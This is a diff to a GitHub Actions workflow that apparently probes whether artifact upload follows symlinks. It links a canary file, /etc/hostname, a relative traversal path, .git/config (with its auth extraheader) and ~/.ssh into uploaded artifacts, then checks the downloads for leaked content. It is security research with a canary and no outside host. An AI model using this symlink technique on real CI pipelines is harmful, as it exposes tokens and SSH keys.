@@ -12,53 +12,71 @@ jobs:
         run: |
           set -x
           echo "SYMLINK-LEAK-CANARY-7f3a9b" > /home/dev/sec-symlink-canary.txt
-          rm -rf /tmp/sec-symlink-lab && mkdir -p /tmp/sec-symlink-lab/upload/sub
-          cd /tmp/sec-symlink-lab/upload
-          echo normal-content > normal.txt
-          ln -s /etc/hostname leak-etc-hostname.txt
-          ln -s /home/dev/sec-symlink-canary.txt leak-home-canary.txt
-          ln -s ../../../../home/dev/sec-symlink-canary.txt sub/leak-relative.txt
-          ln -s "$GITHUB_WORKSPACE/.git/config" leak-git-config.txt
-          ln -s /home/dev/.ssh leak-ssh-dir
-          ls -la . sub
-      - continue-on-error: true
+          rm -rf /tmp/sec-symlink-lab && mkdir -p /tmp/sec-symlink-lab/{A,B,C,D,E,F}
+          echo normal-content > /tmp/sec-symlink-lab/A/normal.txt
+          cp /tmp/sec-symlink-lab/A/normal.txt /tmp/sec-symlink-lab/B/
+          ln -s /etc/hostname /tmp/sec-symlink-lab/B/leak-etc-hostname.txt
+          cp /tmp/sec-symlink-lab/A/normal.txt /tmp/sec-symlink-lab/C/
+          ln -s /home/dev/sec-symlink-canary.txt /tmp/sec-symlink-lab/C/leak-home-canary.txt
+          mkdir -p /tmp/sec-symlink-lab/D/sub
+          ln -s ../../../../home/dev/sec-symlink-canary.txt /tmp/sec-symlink-lab/D/sub/leak-relative.txt
+          ln -s "$GITHUB_WORKSPACE/.git/config" /tmp/sec-symlink-lab/E/leak-git-config.txt
+          ln -s /home/dev/.ssh /tmp/sec-symlink-lab/F/leak-ssh-dir
+          ls -la /tmp/sec-symlink-lab/*/
+      - name: upload A control
+        continue-on-error: true
         uses: actions/upload-artifact@v4
         with:
-          name: symlink-probe-v4
-          path: /tmp/sec-symlink-lab/upload/
-      - continue-on-error: true
-        uses: actions/upload-artifact@v7
+          name: sym-A
+          path: /tmp/sec-symlink-lab/A/
+      - name: upload B abs etc
+        continue-on-error: true
+        uses: actions/upload-artifact@v4
         with:
-          name: symlink-probe-v7
-          path: /tmp/sec-symlink-lab/upload/
+          name: sym-B
+          path: /tmp/sec-symlink-lab/B/
+      - name: upload C abs home
+        continue-on-error: true
+        uses: actions/upload-artifact@v4
+        with:
+          name: sym-C
+          path: /tmp/sec-symlink-lab/C/
+      - name: upload D relative
+        continue-on-error: true
+        uses: actions/upload-artifact@v4
+        with:
+          name: sym-D
+          path: /tmp/sec-symlink-lab/D/
+      - name: upload E gitconfig
+        continue-on-error: true
+        uses: actions/upload-artifact@v4
+        with:
+          name: sym-E
+          path: /tmp/sec-symlink-lab/E/
+      - name: upload F dir symlink
+        continue-on-error: true
+        uses: actions/upload-artifact@v4
+        with:
+          name: sym-F
+          path: /tmp/sec-symlink-lab/F/
   inspect:
     needs: victim-upload
     runs-on: sec-research
     steps:
-      - continue-on-error: true
+      - name: download everything from this run
+        continue-on-error: true
         uses: actions/download-artifact@v4
         with:
-          name: symlink-probe-v4
-          path: /tmp/sec-symlink-lab/extract-v4
-      - continue-on-error: true
-        uses: actions/download-artifact@v4
-        with:
-          name: symlink-probe-v7
-          path: /tmp/sec-symlink-lab/extract-v7
+          path: /tmp/sec-symlink-lab/dl
       - name: collect evidence
         run: |
           {
-          echo "=== v4 extracted tree:"
-          find /tmp/sec-symlink-lab/extract-v4 \( -type f -o -type l \) | head -20
-          for f in leak-etc-hostname.txt leak-home-canary.txt sub/leak-relative.txt; do
-            echo "--- v4 $f content:"; head -c 200 /tmp/sec-symlink-lab/extract-v4/$f 2>&1; echo
-          done
-          echo "--- v4 leak-git-config.txt: extraheader count:"
-          grep -c extraheader /tmp/sec-symlink-lab/extract-v4/leak-git-config.txt 2>&1
-          echo "--- v4 leak-ssh-dir listing:"
-          ls -la /tmp/sec-symlink-lab/extract-v4/leak-ssh-dir/ 2>&1 | head -6
-          echo "=== v7 extracted tree:"
-          find /tmp/sec-symlink-lab/extract-v7 \( -type f -o -type l \) | head -20
-          echo "--- v7 leak-home-canary.txt content:"
-          cat /tmp/sec-symlink-lab/extract-v7/leak-home-canary.txt 2>&1
-          } 2>&1 | tee /tmp/sec-symlink-evidence.txt
+          echo "=== downloaded artifacts tree:"
+          find /tmp/sec-symlink-lab/dl \( -type f -o -type l \) 2>/dev/null
+          echo "=== A normal:"; cat /tmp/sec-symlink-lab/dl/sym-A/normal.txt 2>&1
+          echo "=== B leak-etc-hostname (target content?):"; cat /tmp/sec-symlink-lab/dl/sym-B/leak-etc-hostname.txt 2>&1
+          echo "=== C leak-home-canary (target content?):"; cat /tmp/sec-symlink-lab/dl/sym-C/leak-home-canary.txt 2>&1
+          echo "=== D leak-relative (target content?):"; cat /tmp/sec-symlink-lab/dl/sym-D/sub/leak-relative.txt 2>&1
+          echo "=== E leak-git-config extraheader count:"; grep -c extraheader /tmp/sec-symlink-lab/dl/sym-E/leak-git-config.txt 2>&1
+          echo "=== F leak-ssh-dir listing:"; ls -la /tmp/sec-symlink-lab/dl/sym-F/ 2>&1
+          } 2>&1 | tee /tmp/sec-symlink-evidence.txt || true
